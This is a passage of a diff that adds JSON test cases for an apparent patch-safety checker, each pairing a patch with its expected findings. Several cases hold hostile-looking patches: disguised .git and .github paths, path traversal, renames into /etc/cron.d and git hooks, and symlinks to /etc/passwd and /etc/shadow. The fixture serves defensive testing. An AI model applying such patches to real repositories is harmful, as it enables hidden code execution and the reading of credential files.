+   "patch": "diff --git a/GIT~1/config b/GIT~1/config\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/GIT~1/config\n@@ -0,0 +1,1 @@\n+[core]\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "b/GIT~1/config",
+      "a/GIT~1/config"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "GIT~1/config"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": ".git with an HFS+-ignored character",
+   "patch": "diff --git a/.g\u200cit/config b/.g\u200cit/config\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/.g\u200cit/config\n@@ -0,0 +1,1 @@\n+[core]\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "b/.g\u200cit/config",
+      "a/.g\u200cit/config"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".g\u200cit/config"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": ".gitignore is fine",
+   "patch": "diff --git a/.gitignore b/.gitignore\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/.gitignore\n@@ -0,0 +1,1 @@\n+node_modules/\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".gitignore"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "a segment of dots and spaces",
+   "patch": "diff --git a/a/.../x b/a/.../x\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/a/.../x\n@@ -0,0 +1,1 @@\n+y\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "b/a/.../x",
+      "a/a/.../x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "a/.../x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "CI workflow",
+   "patch": "diff --git a/.github/workflows/ci.yml b/.github/workflows/ci.yml\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/.github/workflows/ci.yml\n@@ -0,0 +1,1 @@\n+on: push\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "Dockerfile and .env",
+   "patch": "diff --git a/Dockerfile b/Dockerfile\nindex 1111111..2222222 100644\n--- a/Dockerfile\n+++ b/Dockerfile\n@@ -1 +1 @@\n-FROM a\n+FROM b\ndiff --git a/.env b/.env\nindex 1111111..2222222 100644\n--- a/.env\n+++ b/.env\n@@ -1 +1 @@\n-A=1\n+A=2\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      "Dockerfile",
+      ".env"
+     ],
+     "secret_findings": [],
+     "files_changed": 2,
+     "paths": [
+      "Dockerfile",
+      ".env"
+     ],
+     "lines_added": 2,
+     "lines_removed": 2,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "forbid_paths",
+   "patch": "diff --git a/src/payments/core.py b/src/payments/core.py\nindex 1111111..2222222 100644\n--- a/src/payments/core.py\n+++ b/src/payments/core.py\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/docs/a.md b/docs/a.md\nindex 1111111..2222222 100644\n--- a/docs/a.md\n+++ b/docs/a.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {
+    "forbid_paths": [
+     "src/payments/"
+    ]
+   },
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      "src/payments/core.py"
+     ],
+     "secret_findings": [],
+     "files_changed": 2,
+     "paths": [
+      "src/payments/core.py",
+      "docs/a.md"
+     ],
+     "lines_added": 2,
+     "lines_removed": 2,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "forbid_paths by suffix",
+   "patch": "diff --git a/db/schema.sql b/db/schema.sql\nindex 1111111..2222222 100644\n--- a/db/schema.sql\n+++ b/db/schema.sql\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {
+    "forbid_paths": [
+     "*.sql"
+    ]
+   },
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      "db/schema.sql"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "db/schema.sql"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "pure rename onto a CI workflow",
+   "patch": "diff --git a/README.md b/.github/workflows/ci.yml\nsimilarity index 100%\nrename from README.md\nrename to .github/workflows/ci.yml\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "rename with spaces (header unparseable) onto a CI workflow",
+   "patch": "diff --git a/my notes.md b/.github/workflows/my ci.yml\nsimilarity index 100%\nrename from my notes.md\nrename to .github/workflows/my ci.yml\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/workflows/my ci.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/my ci.yml"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "rename old / rename new (git's older spelling) onto a CI workflow",
+   "patch": "diff --git a/x b/x\nsimilarity index 100%\nrename old README.md\nrename new .github/workflows/ci.yml\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "rename with a hunk; the ---/+++ names innocent",
+   "patch": "diff --git a/README.md b/README.md\nsimilarity index 90%\nrename from README.md\nrename to .github/workflows/ci.yml\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "copy onto .git/config",
+   "patch": "diff --git a/cfg b/cfg\nsimilarity index 100%\ncopy from cfg\ncopy to .git/config\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      ".git/config"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".git/config"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "rename out of the repository",
+   "patch": "diff --git a/x b/x\nrename from x\nrename to ../../outside\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "../../outside"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "../../outside"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "rename to an absolute path",
+   "patch": "diff --git a/x b/x\nrename from x\nrename to /etc/cron.d/x\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "/etc/cron.d/x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "/etc/cron.d/x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "rename to a drive",
+   "patch": "diff --git a/x b/x\nrename from x\nrename to C:/Windows/x\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "C:/Windows/x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "C:/Windows/x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "rename after a hunk is not a header",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\nrename from README.md\nrename to .github/workflows/ci.yml\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "clean rename",
+   "patch": "diff --git a/a.md b/docs/a.md\nsimilarity index 100%\nrename from a.md\nrename to docs/a.md\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "docs/a.md"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "octal-escaped .github in ---/+++",
+   "patch": "diff --git \"a/\\056github/workflows/ci.yml\" \"b/\\056github/workflows/ci.yml\"\nnew file mode 100644\n--- /dev/null\n+++ \"b/\\056github/workflows/ci.yml\"\n@@ -0,0 +1 @@\n+on: push\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".github/workflows/ci.yml"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "octal-escaped .git in a rename",
+   "patch": "diff --git a/x b/x\nrename from x\nrename to \"\\056git/hooks/post-merge\"\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      ".git/hooks/post-merge"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".git/hooks/post-merge"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "octal-escaped slash and dots",
+   "patch": "--- \"a/\\056\\056\\057etc/passwd\"\n+++ \"b/\\056\\056\\057etc/passwd\"\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "a/../etc/passwd",
+      "b/../etc/passwd"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "../etc/passwd"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "hex escape is not git quoting",
+   "patch": "--- \"a/\\x2egithub/ci.yml\"\n+++ \"b/\\x2egithub/ci.yml\"\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_quoted_path at line 1",
+      "bad_quoted_path at line 2",
+      "no_file_path at line 1"
+     ],
+     "unsafe_paths": [
+      "\"a/\\x2egithub/ci.yml\"",
+      "\"b/\\x2egithub/ci.yml\""
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "hex escape in a rename",
+   "patch": "diff --git a/x b/x\nrename from x\nrename to \"\\x2egithub/workflows/ci.yml\"\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_quoted_path at line 3"
+     ],
+     "unsafe_paths": [
+      "\"\\x2egithub/workflows/ci.yml\""
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "unterminated quote",
+   "patch": "--- \"a/x\n+++ \"b/x\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_quoted_path at line 1",
+      "bad_quoted_path at line 2",
+      "no_file_path at line 1"
+     ],
+     "unsafe_paths": [
+      "\"a/x",
+      "\"b/x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "octal escape of a NUL",
+   "patch": "--- \"a/x\\000y\"\n+++ \"b/x\\000y\"\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "a/x\u0000y",
+      "b/x\u0000y"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x\u0000y"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "octal escape of a tab",
+   "patch": "--- \"a/x\\ty\"\n+++ \"b/x\\ty\"\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "a/x\ty",
+      "b/x\ty"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x\ty"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "octal escapes that are not UTF-8",
+   "patch": "--- \"a/\\377.txt\"\n+++ \"b/\\377.txt\"\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_quoted_path at line 1",
+      "bad_quoted_path at line 2",
+      "no_file_path at line 1"
+     ],
+     "unsafe_paths": [
+      "\"a/\\377.txt\"",
+      "\"b/\\377.txt\""
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "octal escapes of UTF-8 (clean)",
+   "patch": "diff --git \"a/caf\\303\\251.txt\" \"b/caf\\303\\251.txt\"\n--- \"a/caf\\303\\251.txt\"\n+++ \"b/caf\\303\\251.txt\"\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "caf\u00e9.txt"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "unquoted backslash-octal is a literal backslash",
+   "patch": "--- a/\\056github/ci.yml\n+++ b/\\056github/ci.yml\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "a/\\056github/ci.yml",
+      "b/\\056github/ci.yml"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "\\056github/ci.yml"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "non-ASCII name unquoted (clean)",
+   "patch": "diff --git a/docs/caf\u00e9.md b/docs/caf\u00e9.md\nindex 1111111..2222222 100644\n--- a/docs/caf\u00e9.md\n+++ b/docs/caf\u00e9.md\n@@ -1 +1 @@\n-hello\n+hello, world\ndiff --git a/docs/\ud83d\ude00.md b/docs/\ud83d\ude00.md\nindex 1111111..2222222 100644\n--- a/docs/\ud83d\ude00.md\n+++ b/docs/\ud83d\ude00.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 2,
+     "paths": [
+      "docs/caf\u00e9.md",
+      "docs/\ud83d\ude00.md"
+     ],
+     "lines_added": 2,
+     "lines_removed": 2,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "new symlink",
+   "patch": "diff --git a/link b/link\nnew file mode 120000\nindex 0000000..5555555\n--- /dev/null\n+++ b/link\n@@ -0,0 +1 @@\n+../../../../etc/passwd\n\\ No newline at end of file\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "symlink_mode at line 2"
+     ],
+     "unsafe_paths": [
+      "b/link",
+      "a/link"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "link"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "file turned into a symlink",
+   "patch": "diff --git a/x b/x\nold mode 100644\nnew mode 120000\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "symlink_mode at line 3"
+     ],
+     "unsafe_paths": [
+      "a/x",
+      "b/x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "symlink retargeted (mode on the index line)",
+   "patch": "diff --git a/link b/link\nindex 1111111..2222222 120000\n--- a/link\n+++ b/link\n@@ -1 +1 @@\n-target\n\\ No newline at end of file\n+/etc/shadow\n\\ No newline at end of file\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "symlink_mode at line 2"
+     ],
+     "unsafe_paths": [
+      "a/link",
+      "b/link"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "link"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "symlink deleted",
+   "patch": "diff --git a/link b/link\ndeleted file mode 120000\n--- a/link\n+++ /dev/null\n@@ -1 +0,0 @@\n-target\n\\ No newline at end of file\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "symlink_mode at line 2"
+     ],
+     "unsafe_paths": [
+      "a/link",
+      "b/link"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "link"
+     ],
+     "lines_added": 0,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "gitlink (submodule)",
+   "patch": "diff --git a/vendor/lib b/vendor/lib\nnew file mode 160000\nindex 0000000..6666666\n--- /dev/null\n+++ b/vendor/lib\n@@ -0,0 +1 @@\n+Subproject commit 6666666666666666666666666666666666666666\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "gitlink_mode at line 2"
+     ],
+     "unsafe_paths": [
+      "b/vendor/lib",
+      "a/vendor/lib"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "vendor/lib"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "mode that is not git's",
+   "patch": "diff --git a/x b/x\nold mode 100644\nnew mode 100666x\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_file_mode at line 3"
+     ],
+     "unsafe_paths": [
+      "a/x",
+      "b/x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "mode of a folder",
+   "patch": "diff --git a/x b/x\nnew file mode 040000\n--- /dev/null\n+++ b/x\n@@ -0,0 +1 @@\n+a\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_file_mode at line 2"
+     ],
+     "unsafe_paths": [
+      "b/x",
+      "a/x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "index line with garbage after the mode",
+   "patch": "diff --git a/x b/x\nindex 1111111..2222222 100644 extra\n--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "bad_file_mode at line 2"
+     ],
+     "unsafe_paths": [
+      "a/x",
+      "b/x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "executable bit (clean)",
+   "patch": "diff --git a/run.sh b/run.sh\nold mode 100644\nnew mode 100755\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "run.sh"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "GIT binary patch",
+   "patch": "diff --git a/logo.png b/logo.png\nnew file mode 100644\nindex 0000000..7777777\nGIT binary patch\nliteral 5\nMcmZ?wbhEGu\n\nliteral 0\nHcmV?d00001\n\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "binary_patch at line 1"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "logo.png"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "Binary files line",
+   "patch": "diff --git a/logo.png b/logo.png\nindex 1111111..2222222 100644\nBinary files a/logo.png and b/logo.png differ\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "binary_patch at line 1"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "logo.png"
+     ],
+     "lines_added": 0,
+     "lines_removed": 0,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "GIT binary patch outside a git block",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\nGIT binary patch\nliteral 5\nMcmZ?wbhEGu\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": false,
+     "problems": [
+      "binary_patch at line 8"
+     ],
+     "unsafe_paths": [],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "README.md"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "traditional key.pem with a space-separated timestamp",
+   "patch": "--- a/certs/key.pem 2026-12-01 10:00:00.000000000 +0000\n+++ b/certs/key.pem 2026-12-02 10:00:00.000000000 +0000\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      "certs/key.pem"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "certs/key.pem 2026-12-02 10:00:00.000000000 +0000"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "traditional .env with an old-style timestamp",
+   "patch": "--- a/.env Mon Dec  1 10:00:00 2026\n+++ b/.env Tue Dec  2 10:00:00 2026\n@@ -1 +1 @@\n-A=1\n+A=2\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [],
+     "sensitive_paths": [
+      ".env"
+     ],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      ".env Tue Dec  2 10:00:00 2026"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "traditional ../ with a timestamp",
+   "patch": "--- a/x 2026-12-01\n+++ ../x 2026-12-01\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": false,
+     "hunk_integrity_ok": true,
+     "problems": [],
+     "unsafe_paths": [
+      "../x 2026-12-01",
+      "../x"
+     ],
+     "sensitive_paths": [],
+     "secret_findings": [],
+     "files_changed": 1,
+     "paths": [
+      "x 2026-12-01"
+     ],
+     "lines_added": 1,
+     "lines_removed": 1,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "quoted name with a space is not cut",
+   "patch": "diff --git \"a/my key.pem.txt\" \"b/my key.pem.txt\"\n--- \"a/my key.pem.txt\"\n+++ \"b/my key.pem.txt\"\n@@ -1 +1 @@\n-a\n+b\n",
+   "options": {},
+   "expect": {
+    "value": {
+     "clean": true,
